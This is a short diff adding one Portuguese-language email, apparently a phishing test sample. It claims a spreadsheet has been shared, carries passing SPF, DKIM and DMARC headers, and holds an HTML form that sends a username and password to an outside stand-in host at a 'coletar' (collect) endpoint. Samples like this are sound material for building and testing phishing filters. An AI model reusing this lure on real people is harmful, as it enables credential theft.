@@ -1,0 +1,7 @@
+From: contato@servico.example
+Subject: Uma planilha foi compartilhada
+Authentication-Results: mx.example; spf=pass; dkim=pass; dmarc=pass
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<p>Abra a planilha enviada pela equipe. Identifique-se para visualizar.</p><form action="https://documento-compartilhado.example/coletar"><input name="usuario"><input name="segredo" type="password"><button>Visualizar planilha</button></form>
